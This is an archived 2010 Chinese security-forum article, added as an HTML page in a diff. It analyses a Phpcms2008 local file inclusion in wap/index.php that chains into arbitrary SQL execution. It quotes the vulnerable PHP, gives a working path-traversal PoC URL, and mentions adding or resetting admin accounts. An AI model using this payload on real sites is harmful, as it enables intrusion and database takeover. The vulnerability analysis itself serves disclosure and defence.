@@ -1,0 +1,202 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Phpcms2008本地文件包含漏洞及利用：任意SQL语句执行</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Phpcms2008本地文件包含漏洞及利用：任意SQL语句执行</h1>
+
+<div class="meta">
+
+作者：oldjun
+
+<br>
+
+发布时间：2010-09-07 12:49:32
+
+<br>
+
+浏览：3815
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Phpcms2008本地文件包含漏洞及利用：任意SQL语句执行</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2010-09-07 12:49:32</span>
+<span class="meta_comments"><a href="articles-1361.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-55.html" title="oldjun" rel="author" class="article-meta-data"><i class="fa fa-user"></i>oldjun</a></span>
+                        <span class="meta_eyes">3815</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">最近一直做马后炮了，于是被人鄙视；但没办法，做出头鸟也被人嘲笑！反正这些玩意丢我这里也没啥用，只会烂在硬盘里！于是，只要有点风吹草动，我就公布吧。乌云的文章在此：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.wooyun.org%2Fbug.php%3Faction%3Dview%26amp%3Bid%3D497" target="_blank">http://www.wooyun.org/bug.php?action=view&amp;id=497</a>，文章暂时还没有公布详情...于是...我说一下。<br>
+<br>
+Phpcms2008之前已经暴过很多问题了，但这个本地包含一直无人提起，小明曾经在t00ls里核心版块说过，但其实这个本地包含即使不通过旁注也是有办法利用的，那就是增加管理员或者修改管理员密码！<br>
+<br>
+好了，先说本地包含，有几处，我不知道乌云上说的是哪一处，于是我就当其说的是最明显的那处吧。很明显的漏洞，不知道为啥还在phpcms中出现，先看代码：<br>
+<br>
+文件在wap/index.php<div id="code0"><pre><code class="php">&lt;?php<br>
+include '../include/common.inc.php';<br>
+include './include/global.func.php';<br>
+$lang = include './include/lang.inc.php';<br>
+if(preg_match('/(mozilla|m3gate|winwap|openwave)/i', $_SERVER['HTTP_USER_AGENT'])) <br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; header('location:../');//判断，调试时先注释掉，from [url]http://www.oldjun.com[/url]<br>
+}<br>
+wmlHeader($PHPCMS['sitename']);//判断，调试时先注释掉，from [url]http://www.oldjun.com[/url]<br>
+<br>
+$action = isset($action) &amp;&amp; !empty($action) ? $action : 'index';//直接把action带进来了，from [url]http://www.oldjun.com[/url]<br>
+<br>
+if($action) <br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; include './include/'.$action.'.inc.php';//本地包含，from [url]http://www.oldjun.com[/url]<br>
+}<br>
+<br>
+$html =&nbsp;&nbsp;CHARSET != 'utf-8' ? iconv(CHARSET, 'utf-8', $html) : $html;<br>
+echo str_replace('<br>
+', "<br>
+\n", $html);<br>
+wmlFooter();<br>
+?&gt;</code></pre></div>去掉几处判断条件就可以调试了，action没有进行限制与过滤，然后悲剧的全局：<div id="code1"><pre><code class="php">if($_REQUEST)<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if(MAGIC_QUOTES_GPC)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $_REQUEST = new_stripslashes($_REQUEST);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if($_COOKIE) $_COOKIE = new_stripslashes($_COOKIE);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; extract($db-&gt;escape($_REQUEST), EXTR_SKIP);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; else<br>
+&nbsp; &nbsp; &nbsp; &nbsp; {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $_POST = $db-&gt;escape($_POST);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $_GET = $db-&gt;escape($_GET);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $_COOKIE = $db-&gt;escape($_COOKIE);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; @extract($_POST,EXTR_SKIP);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; @extract($_GET,EXTR_SKIP);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; @extract($_COOKIE,EXTR_SKIP);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if(!defined('IN_ADMIN')) $_REQUEST = filter_xss($_REQUEST, ALLOWED_HTMLTAGS);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if($_COOKIE) $db-&gt;escape($_COOKIE);<br>
+}</code></pre></div>于是可以成功本地包含，剩下来的就是这个本地包含怎么利用的问题了。包含的文件限制为*.inc.php，phpcms的开发者非常喜欢用这个命名规则，于是好多好多文件都是说明什么.inc.php，随便包含一个有利用价值的即可，随便找找：<br>
+<br>
+formguide/admin/include/fields/datetime/field_add.inc.php<div id="code2"><pre><code class="php">&lt;?php <br>
+if($dateformat == 'date')<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $sql = "ALTER TABLE `$tablename` ADD `$field` DATE NOT NULL DEFAULT '0000-00-00'";<br>
+}<br>
+elseif($dateformat == 'datetime')<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $sql = "ALTER TABLE `$tablename` ADD `$field` DATETIME NOT NULL DEFAULT '0000-00-00 00:00:00'";<br>
+}<br>
+elseif($dateformat == 'int')<br>
+{<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if($format)<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $sql = "ALTER TABLE `$tablename` ADD `$field` INT UNSIGNED NOT NULL DEFAULT '0'";<br>
+}<br>
+<br>
+$db-&gt;query($sql);//$sql等于没有初始化，from [url]http://www.oldjun.com[/url]<br>
+?&gt;</code></pre></div>$dateformat不初始化，$sql就没有初始化，于是直接可以执行了：<br>
+<br>
+POC：<br>
+<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2F127.0.0.1%2Fphpcms%2Fwap%2Findex.php%3Faction%3D..%2F..%2Fformguide%2Fadmin%2Finclude%2Ffields%2Fdatetime%2Ffield_add%26amp%3Bsql%3Dselect" target="_blank">http://127.0.0.1/phpcms/wap/index.php?action=../../formguide/admin/include/fields/datetime/field_add&amp;sql=select</a> 1</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/00/55_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-55.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">oldjun</span></a><span class="posts">132篇文章</span><span class="posts">575篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
